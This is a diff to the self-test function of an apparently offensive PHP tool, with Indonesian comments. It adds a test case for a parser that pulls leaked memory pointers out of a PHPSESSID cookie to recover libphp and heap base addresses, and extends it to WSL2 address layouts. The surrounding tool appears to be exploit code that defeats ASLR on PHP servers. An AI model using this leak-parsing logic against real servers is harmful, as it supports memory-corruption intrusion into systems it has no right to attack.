@@ -1881,13 +1881,26 @@ function cmd_selftest() {
     $p2sLeak = p2s_parse_leak($p2sResp, $p2sP);
     $p2sLeakBad = p2s_parse_leak("HTTP/1.1 200 OK\r\nSet-Cookie: PHPSESSID=abc\r\n\r\n", $p2sP);
     $p2sLeakZero = p2s_parse_leak("HTTP/1.1 200 OK\r\nSet-Cookie: PHPSESSID=" . rawurlencode(str_repeat("\0", 512)) . "\r\n\r\n", $p2sP);
+    // kasus kernel mmap_rnd_bits=32 (WSL2): pointer di 0x79.. bukan 0x7f.. (top qword 0x79968f1cbb60 = libphp 0x79968eb6d000 + 0x65eb60)
+    $p2sLib2 = 0x79968eb6d000;
+    $p2sMain2 = 0x79968ce00000;
+    $p2sW2 = [];
+    for ($i = 0; $i < 1095; $i++) $p2sW2[] = $p2sLib2 + $p2sDtor;
+    for ($i = 0; $i < 200; $i++) $p2sW2[] = 0x79968c9f2b00 + $i * 0x100;
+    for ($i = 0; $i < 87; $i++) $p2sW2[] = $p2sMain2 + 0x1000 + $i * 0x40;
+    for ($i = 0; $i < 79; $i++) $p2sW2[] = 0x79968c600000 + 0x1000 + $i * 0x40;
+    $p2sPay2 = '';
+    foreach ($p2sW2 as $w) $p2sPay2 .= pack('P', $w);
+    $p2sLeakLow = p2s_parse_leak("HTTP/1.1 200 OK\r\nSet-Cookie: PHPSESSID=" . rawurlencode($p2sPay2) . "\r\n\r\n", $p2sP);
     $okP2sLeak = !empty($p2sLeak['ok'])
         && $p2sLeak['decoded'] === strlen($p2sPayload)
         && $p2sLeak['dtor'] === $p2sZdtor && $p2sLeak['dtor_count'] === 50
         && $p2sLeak['libphp'] === $p2sLib
         && count($p2sLeak['mains']) === 1 && $p2sLeak['mains'][0] === $p2sMainB
-        && empty($p2sLeakBad['ok']) && empty($p2sLeakZero['ok']);
-    $okP2sLeak ? ok('p2s_parse_leak: rawurldecode cookie, modus qword = zval_ptr_dtor -> libphp, main bucket count 87 + delta lolos (decoy/short delta dibuang), cookie pendek/0 pointer ditolak')
+        && empty($p2sLeakBad['ok']) && empty($p2sLeakZero['ok'])
+        && !empty($p2sLeakLow['ok']) && $p2sLeakLow['libphp'] === $p2sLib2 && $p2sLeakLow['dtor_count'] === 1095
+        && count($p2sLeakLow['mains']) === 1 && $p2sLeakLow['mains'][0] === $p2sMain2;
+    $okP2sLeak ? ok('p2s_parse_leak: rawurldecode cookie, modus qword = zval_ptr_dtor -> libphp, main bucket count 87 + delta lolos (decoy/short delta dibuang), cookie pendek/0 pointer ditolak, pointer 0x79.. (mmap_rnd_bits=32) ikut kebaca')
         : bad('p2s_parse_leak: ' . json_encode($p2sLeak));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
